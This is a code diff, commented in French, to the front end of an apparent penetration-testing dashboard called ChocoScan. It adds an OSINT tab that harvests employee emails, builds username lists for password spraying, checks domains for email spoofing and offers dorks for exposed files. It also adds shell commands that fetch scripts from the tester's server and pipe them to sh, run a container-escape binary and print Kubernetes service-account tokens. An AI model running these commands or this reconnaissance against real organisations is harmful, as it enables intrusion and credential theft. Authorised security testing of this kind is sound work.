@@ -1016,6 +1016,7 @@ function newWorkspaceDialog(prefill) {
 // ── Mascotte Noctali shiny (une pose dédiée par onglet) ───────────────────────
 const NOCTALI = {
   dashboard: { img: "/static/noctali/dashboard.png" },
+  osint: { img: "/static/noctali/osint.png" },
   recon: { img: "/static/noctali/recon.png" },
   enum: { img: "/static/noctali/enum.png" },
   ad: { img: "/static/noctali/ad.png" },
@@ -1103,7 +1104,7 @@ function render() {
 
   // Bug bounty : dans l'onglet Cloud, seulement les outils sans identifiants (🌐)
   const tools = S.reg.tools.filter((t) => t.phase === S.phase
-    && !(S.state.mode === "bounty" && t.access && t.access.id !== "anon"));
+    && !(S.state.mode === "bounty" && ((t.access && t.access.id !== "anon") || t.nobounty)));
   $("#tool-grid").replaceChildren(...tools.map(toolCard));
   if (!SPECIAL.has(S.phase))
     $("#tool-grid").append(h("div", { class: "card add", onclick: () => toolDialog({ phase: S.phase }) }, "+ Ajouter un outil"));
@@ -1146,6 +1147,13 @@ function render() {
       + "de tester, vise-en un, capture (handshake ou PMKID) ou teste le WPS, casse la clé, connecte-toi, puis crée une cible pour le réseau. "
       + "Les outils refusent tout réseau hors scope et toute désauthentification en broadcast."));
     $("#extra").append(wifiBlock());
+  }
+  if (S.phase === "osint") {
+    $("#phase-actions").prepend(h("p", { class: "hint" },
+      "Avant la recon : l'organisation en sources ouvertes, sans rien envoyer au client. Déclare ses domaines et son organisation GitHub, "
+      + "récolte les adresses (theHarvester), déduis le format des identifiants et remplis la liste d'utilisateurs (kerbrute, spraying), "
+      + "vérifie si son domaine peut être usurpé par e-mail, puis cherche des secrets dans ses dépôts publics."));
+    $("#extra").append(osintBlock());
   }
   if (S.phase === "cloud") {
     $("#phase-actions").prepend(h("p", { class: "hint" }, S.state.mode === "bounty"
@@ -2043,6 +2051,106 @@ function cloudReportsPanel(c) {
       c.roadrecon_db ? "base roadrecon.db prête (« ROADrecon : interface web »)" : "") : null);
 }
 
+// ── OSINT ─────────────────────────────────────────────────────────────────────
+function osintBlock() {
+  const box = h("div");
+  (async () => {
+    let o;
+    try { o = await api(`/api/workspaces/${S.ws}/osint`); } catch (e) { box.replaceChildren(h("p", { class: "muted" }, e.message)); return; }
+    if (S.phase !== "osint") return;
+    box.replaceChildren(osintScopePanel(o), osintEmailsPanel(o), osintUsersPanel(o), osintMailPanel(o), osintDorksPanel(o),
+      findingsBlock(["osint"]));
+  })();
+  return box;
+}
+
+function osintScopePanel(o) {
+  const ta = h("textarea", { rows: 3, placeholder: "contoso.com\ngithub.com/contoso" });
+  ta.value = (o.scope || []).join("\n");
+  const save = async () => {
+    try {
+      await api(`/api/workspaces/${S.ws}`, { method: "PATCH", body: { osint_scope: ta.value.split("\n").map((x) => x.trim()).filter(Boolean) } });
+      await refreshState(); toast("Scope OSINT enregistré"); render();
+    } catch (e) { toast(e.message, true); }
+  };
+  return h("div", { class: "panel" }, h("h3", {}, "Scope OSINT"),
+    h("p", { class: "muted small" }, "Les domaines de l'organisation et son organisation GitHub, un par ligne. Le domaine de la cible compte déjà. On ne cherche que l'organisation et ses adresses professionnelles, jamais les comptes personnels de quelqu'un."),
+    ta, h("div", { class: "row" }, h("button", { class: "small", onclick: save }, "Enregistrer le scope")));
+}
+
+function osintEmailsPanel(o) {
+  const emails = (o.emails || []).filter((e) => e.in_scope);
+  const fmt = o.format && o.format.format;
+  const addFromEmails = async () => {
+    try {
+      const r = await api(`/api/workspaces/${S.ws}/osint/users`, { method: "POST", body: { from_emails: true } });
+      await refreshState(); toast(`${r.added} utilisateur(s) ajouté(s) à la liste`); render();
+    } catch (e) { toast(e.message, true); }
+  };
+  return h("div", { class: "panel" }, h("h3", {}, `Adresses de l'organisation (${emails.length})`),
+    emails.length
+      ? h("div", {},
+          fmt ? h("p", {}, "Format probable : ", h("strong", {}, fmt), ` (ex : ${o.format.example}), ${Math.round(o.format.share * 100)} % des adresses.`) : null,
+          h("div", { class: "row left wrap" }, ...emails.slice(0, 60).map((e) => h("span", { class: "badge" }, e.email)),
+            emails.length > 60 ? h("span", { class: "muted small" }, `… et ${emails.length - 60} autre(s)`) : null),
+          h("div", { class: "row left" },
+            h("button", { class: "small", disabled: !o.people_new, onclick: addFromEmails },
+              o.people_new ? `Ajouter ${o.people_new} identifiant(s) à la liste d'utilisateurs` : "Identifiants déjà dans la liste"),
+            S.state.mode === "bounty" ? null : h("button", { class: "small ghost", onclick: () => wifiRun("osint-holehe", { email: (emails.find((e) => e.person) || emails[0]).email }) }, "holehe sur une adresse")))
+      : h("p", { class: "muted small" }, "Lance « Adresses et sous-domaines (theHarvester) » : les adresses du domaine arrivent ici, les sous-domaines dans Recon."));
+}
+
+function osintUsersPanel(o) {
+  const ta = h("textarea", { rows: 4, placeholder: "Jean Dupont\nMarie-Claire Martin\nDURAND Paul" });
+  const sel = h("select", {}, ...Object.entries(o.formats || {}).map(([k, ex]) =>
+    h("option", { value: k, selected: o.format && o.format.format === k }, `${k} (${ex})`)));
+  const go = async () => {
+    const names = ta.value.split("\n").map((x) => x.trim()).filter(Boolean);
+    if (!names.length) return toast("Colle au moins un « Prénom Nom »", true);
+    try {
+      const r = await api(`/api/workspaces/${S.ws}/osint/users`, { method: "POST", body: { names, format: sel.value } });
+      await refreshState(); toast(`${r.added} identifiant(s) ajouté(s) (${r.sample.join(", ")}…)`); ta.value = "";
+    } catch (e) { toast(e.message, true); }
+  };
+  return h("div", { class: "panel" }, h("h3", {}, "Noms → identifiants"),
+    h("p", { class: "muted small" }, "Colle les noms des employés trouvés (site, LinkedIn, organigramme), choisis le format : ChocoScan génère les identifiants (accents retirés) et les ajoute à la liste d'utilisateurs de l'onglet AD (kerbrute, AS-REP roasting, spraying)."),
+    ta, h("div", { class: "row" }, h("label", {}, "Format ", sel), h("button", { class: "small", onclick: go }, "Générer et ajouter")));
+}
+
+function osintMailPanel(o) {
+  if (!(o.mail || []).length)
+    return h("div", { class: "panel" }, h("h3", {}, "Messagerie"),
+      h("p", { class: "muted small" }, "Lance « Usurpation d'e-mail (SPF / DMARC) » : fournisseur (Microsoft 365, Google), SPF, DMARC et verdict."));
+  return h("div", { class: "panel" }, h("h3", {}, "Messagerie"),
+    h("table", {}, h("thead", {}, h("tr", {}, ...["Domaine", "Fournisseur", "SPF", "DMARC", "Usurpation"].map((x) => h("th", {}, x)))),
+      h("tbody", {}, o.mail.map((m) => h("tr", {},
+        h("td", {}, m.domain), h("td", {}, m.provider || (m.mx || [])[0] || "—"),
+        h("td", { class: "small" }, m.spf_all || (m.spf ? "?" : "aucun")), h("td", { class: "small" }, m.dmarc ? `p=${m.policy || "?"}` : "aucun"),
+        h("td", {}, m.spoofable ? h("span", { class: "badge noisy", title: (m.issues || []).join(", ") }, "possible")
+          : h("span", { class: "badge ok" }, "bloquée")))))));
+}
+
+const DORKS = [
+  ["Documents publiés", (d) => `site:${d} (filetype:pdf OR filetype:docx OR filetype:xlsx OR filetype:pptx)`],
+  ["Pages de connexion", (d) => `site:${d} (inurl:login OR inurl:signin OR inurl:admin OR intitle:login)`],
+  ["Fichiers sensibles", (d) => `site:${d} (ext:env OR ext:sql OR ext:bak OR ext:log OR ext:conf)`],
+  ["Index de dossiers", (d) => `site:${d} intitle:"index of"`],
+  ["Adresses e-mail", (d) => `"@${d}"`],
+  ["Code sur GitHub", (d) => `site:github.com "${d}"`],
+  ["Pastes et tickets", (d) => `(site:pastebin.com OR site:trello.com OR site:atlassian.net) "${d}"`],
+  ["Buckets", (d) => `(site:s3.amazonaws.com OR site:blob.core.windows.net OR site:storage.googleapis.com) "${d.split(".")[0]}"`],
+];
+
+function osintDorksPanel(o) {
+  const domains = o.domains || [];
+  if (!domains.length) return h("div");
+  const d = domains[0];
+  return h("details", { class: "panel" }, h("summary", {}, h("strong", {}, `Recherches Google (dorks) pour ${d}`)),
+    h("p", { class: "muted small" }, "Des liens à ouvrir toi-même : ChocoScan ne fait aucune requête à Google."),
+    h("ul", {}, DORKS.map(([label, q]) => h("li", {}, h("a", { href: `https://www.google.com/search?q=${encodeURIComponent(q(d))}`,
+      target: "_blank", rel: "noreferrer" }, label), " ", h("code", { class: "small" }, q(d))))));
+}
+
 // ── Lancement d'un outil ──────────────────────────────────────────────────────
 const LABELS = { hash_mode: "Mode hashcat (-m)", hashfile: "Fichier de hashes", wordlist_passwords: "Wordlist",
   wordlist_users: "Liste d'utilisateurs", wordlist_dirs: "Wordlist", wordlist_vhosts: "Wordlist", target: "Cible", url: "URL", domain: "Domaine", query: "Recherche", user: "Utilisateur",
@@ -2051,7 +2159,9 @@ const LABELS = { hash_mode: "Mode hashcat (-m)", hashfile: "Fichier de hashes", 
   wifi_iface: "Carte Wi-Fi", mon_iface: "Interface moniteur", bssid: "BSSID", channel: "Canal", essid: "ESSID",
   client: "Client (MAC)", capture: "Capture (.cap / .pcapng)", deauth_count: "Paquets de désauthentification",
   aws_profile: "Profil AWS", pacu_session: "Session Pacu", cloud_domain: "Domaine du client", cloud_keyword: "Mot-clé",
-  cloud_tenant: "Tenant (ID ou domaine)", bucket: "Bucket S3" };
+  cloud_tenant: "Tenant (ID ou domaine)", bucket: "Bucket S3",
+  docker_port: "Port de l'API Docker", k8s_port: "Port de l'API Kubernetes", k8s_token: "Jeton de compte de service (vide = anonyme)",
+  osint_domain: "Domaine de l'organisation", github_org: "Organisation GitHub", email: "Adresse professionnelle" };
 
 function defaultValue(v, tool = null) {
   const st = S.state;
@@ -2063,6 +2173,12 @@ function defaultValue(v, tool = null) {
   if (["bssid", "channel", "essid"].includes(v) && st.wifi_target) return st.wifi_target[v] || "";
   if (v === "capture" && (st.wifi_captures || []).length) return st.wifi_captures[st.wifi_captures.length - 1];
   if (["cloud_domain", "cloud_keyword", "cloud_tenant", "bucket", "pacu_session"].includes(v)) return cloudDefault(v, st);
+  if (v === "osint_domain") return (st.osint_scope || []).find((e) => !e.startsWith("github.com/")) || st.domain || "";
+  if (v === "github_org") { const g = (st.osint_scope || []).find((e) => e.startsWith("github.com/")); return g ? g.split("/")[1] : ""; }
+  if (v === "email") {           // une adresse de personne (prenom.nom) plutôt que contact@
+    const all = st.osint_emails || [];
+    return (all.find((e) => /[._-]/.test(e.email.split("@")[0])) || all[0] || {}).email || "";
+  }
   if (v === "user" || v === "password") {     // le meilleur identifiant de l'onglet Identifiants
     const pw = st.creds.filter((c) => c.kind === "mot de passe" && c.user);
     const c = pw.find((x) => x.valid) || pw.find((x) => x.valid == null);
@@ -2376,6 +2492,16 @@ function shellCommands() {
     ["Qui suis-je", "id; hostname; uname -a; (ip -br a || ifconfig) 2>/dev/null; sudo -n -l 2>/dev/null", "Utilisateur, groupes, noyau, réseau, sudo sans mot de passe"],
     ["linpeas", `(curl -s ${base}/linpeas.sh || wget -qO- ${base}/linpeas.sh) | sh`,
       `Télécharge linpeas depuis « Servir linpeas/winpeas » (${base}) et le lance ; filtre ensuite avec Importants`],
+    ["Conteneur ?", "ls -la /.dockerenv 2>/dev/null; grep -qaE 'docker|kubepods|containerd' /proc/1/cgroup && echo '[!] dans un conteneur'; "
+      + "ls -la /var/run/docker.sock /run/containerd/containerd.sock 2>/dev/null; ls /var/run/secrets/kubernetes.io/serviceaccount 2>/dev/null && echo '[!] pod Kubernetes'; "
+      + "capsh --print 2>/dev/null | grep -i current; env | grep -i kube",
+      "Docker ou Kubernetes ? Socket Docker monté, jeton de compte de service, capacités (cap_sys_admin = évasion probable)"],
+    ["deepce", `(curl -s ${base}/deepce.sh || wget -qO- ${base}/deepce.sh) | sh`,
+      `Évasion de conteneur Docker : télécharge deepce.sh depuis « Servir linpeas/winpeas » (${base}) et le lance`],
+    ["CDK", `(curl -so /tmp/cdk ${base}/cdk || wget -qO /tmp/cdk ${base}/cdk) && chmod +x /tmp/cdk && /tmp/cdk evaluate`,
+      `Docker et Kubernetes : CDK (binaire « cdk » dans le dossier servi, ${base}) cherche les failles du conteneur`],
+    ["Jeton K8s", "cat /var/run/secrets/kubernetes.io/serviceaccount/token; echo; cat /var/run/secrets/kubernetes.io/serviceaccount/namespace",
+      "Jeton du compte de service du pod : colle-le dans « API Kubernetes (kubectl) » (Énumération) pour voir ses droits"],
     ["Ctrl-C", "\x03", "Envoie Ctrl-C (seulement après le PTY, sinon le shell meurt)"],
   ];
 }
